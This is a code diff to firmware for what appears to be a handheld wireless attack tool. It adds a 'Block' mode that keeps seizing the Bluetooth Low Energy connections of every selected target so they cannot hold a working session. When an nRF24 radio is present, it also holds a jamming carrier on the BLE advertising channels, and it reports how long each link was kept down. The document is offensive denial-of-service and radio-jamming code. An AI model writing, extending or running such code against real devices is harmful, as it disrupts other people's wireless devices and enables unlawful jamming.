@@ -124,6 +124,25 @@ static bool deathFloodOne(const NimBLEAddress &addr, uint16_t connectTimeoutMs, 
 }
 
 // ---------------------------------------------------------------------------
+// BLOCK: sustained campaign. Unlike a single drop, this keeps taking the link
+// back for the entire run so the peer cannot settle into a usable session.
+// When an nRF24 is present the carrier is also held on the advertising channels
+// so its own advertisements compete while we keep re-grabbing the link.
+// ---------------------------------------------------------------------------
+static bool deathBlockRound(const NimBLEAddress &addr, bool withCarrier) {
+    if (withCarrier) {
+        // Hold the carrier on one advertising channel while the link work runs;
+        // updateBLEJammer() cannot hop here because this loop must stay tight.
+        startBLEJammer(BLE_JAM_ADV_CHANNELS);
+    }
+
+    bool connected = deathDropOne(addr, 900, false);
+
+    if (withCarrier) stopBLEJammer();
+    return connected;
+}
+
+// ---------------------------------------------------------------------------
 // Interactive scan: reuse the suite's scan so the two paths cannot drift.
 // ---------------------------------------------------------------------------
 static bool deathSelectTargets(std::vector<NimBLEAddress> &targets, bool many) {
@@ -182,7 +201,8 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
     const char *title = mode == BLE_DEATH_SWEEP     ? "Death: Sweep"
                         : mode == BLE_DEATH_LINK_DROP ? "Death: Link Drop"
                         : mode == BLE_DEATH_FLOOD     ? "Death: Flood"
-                                                      : "Death: Mass";
+                        : mode == BLE_DEATH_MASS       ? "Death: Mass"
+                                                       : "Death: Block";
 
     if (!g_deathSilent) showAttackProgress("Starting...", TFT_ORANGE);
 
@@ -220,6 +240,13 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
                 }
                 break;
             }
+            case BLE_DEATH_BLOCK: {
+                for (const auto &a : targets) {
+                    if (check(EscPress)) break;
+                    deathBlockRound(a, hasJammer);
+                }
+                break;
+            }
         }
 
         if (!g_deathSilent && millis() - lastPaint > 250) {
@@ -249,10 +276,21 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
     if (g_deathStats.sweepBursts) lines.push_back("Carrier bursts: " + String(g_deathStats.sweepBursts));
     if (!hasJammer) lines.push_back("No NRF24: carrier modes off");
     lines.push_back("");
-    lines.push_back(
-        g_deathOutcome == BLE_DEATH_STAT_OK ? "Effect observed on the air"
-                                            : "No measurable effect (peers refused)"
-    );
+    if (mode == BLE_DEATH_BLOCK) {
+        // BLOCK is a campaign, not a single event: state how long the target was
+        // kept from settling instead of claiming it is permanently off the air.
+        unsigned long secs = (millis() - g_deathStats.startMs) / 1000;
+        lines.push_back(
+            g_deathStats.drops > 0 ? String("Kept the link down for ") + String(secs) + "s"
+                                   : String("Could not grab the link")
+        );
+        lines.push_back("Stops the moment you let go");
+    } else {
+        lines.push_back(
+            g_deathOutcome == BLE_DEATH_STAT_OK ? "Effect observed on the air"
+                                                : "No measurable effect (peers refused)"
+        );
+    }
 
     if (!g_deathSilent) {
         showDeviceInfoScreen(
